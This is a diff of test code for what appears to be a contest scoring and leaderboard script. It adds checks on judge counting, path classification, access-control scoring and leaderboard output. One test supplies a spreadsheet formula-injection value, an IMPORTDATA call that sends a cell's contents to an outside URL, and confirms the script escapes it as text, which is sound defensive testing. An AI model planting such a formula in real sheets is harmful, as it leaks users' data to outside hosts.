@@ -42,6 +42,8 @@ test('each judge counts once per team, test scores never count, and teams are ra
       judgeRow('ann', 'Alpha', 30),
       judgeRow('Ben', 'Alpha', 50),
       judgeRow('TEST run', 'Beta', 50),
+      judgeRow('Test judge', 'Beta', 50),
+      judgeRow('test_2', 'Beta', 50),
     ]
   );
   assert.deepEqual(
@@ -87,6 +89,24 @@ test('access control is recognised in its common forms and not in a contract wit
 test('tests, dependencies and contracts are told apart by path', () => {
   assert.ok(src.isTestPath_('test/LayBy.t.sol') && src.isTestPath_('src/a.test.js'));
   assert.ok(src.isVendorPath_('lib/forge-std/src/Test.sol'));
+  assert.ok(!src.isContractPath_('.deps/npm/@openzeppelin/contracts/access/Ownable.sol'));
+  assert.ok(!src.isReadmePath_('.deps/npm/@openzeppelin/contracts/README.md'));
   assert.ok(src.isContractPath_('contracts/LayBy.sol'));
   assert.ok(!src.isContractPath_('script/Deploy.s.sol') && !src.isContractPath_('test/LayBy.t.sol'));
+});
+
+test('keeping the starter contract unchanged earns no access-control points', () => {
+  const starterOnly = src.STARTER_SOURCE;
+  assert.equal(src.accessControlScore_(starterOnly, src.makeSketch_(starterOnly)), 0);
+  const own =
+    starterOnly +
+    '\ncontract Vault { mapping(address => uint256) public paid; function pay() external { require(msg.sender != address(0)); paid[msg.sender] += 1; } }';
+  assert.equal(src.accessControlScore_(own, src.makeSketch_(own)), 5);
+});
+
+test('a team name read back from the sheet as a formula is written to the leaderboard as text', () => {
+  const when = new Date();
+  const [row] = src.leaderboardRows_([autoRow(when, '=IMPORTDATA("https://example.org/?"&A1)', 10, 40, '+flag')], []);
+  assert.equal(row[1], '\'=IMPORTDATA("https://example.org/?"&A1)');
+  assert.equal(row[8], "'+flag");
 });
